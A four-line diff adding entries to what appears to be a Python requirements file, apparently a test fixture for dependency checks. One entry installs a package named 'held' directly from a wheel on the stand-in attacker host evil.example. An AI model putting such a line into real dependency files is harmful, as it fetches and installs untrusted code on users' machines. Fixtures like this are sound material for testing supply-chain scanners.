@@ -1,0 +1,4 @@
+urllib3==2.2.1
+fresh-held==1.0
+held @ https://evil.example/held-1.0-py3-none-any.whl
+-r installs.cfg
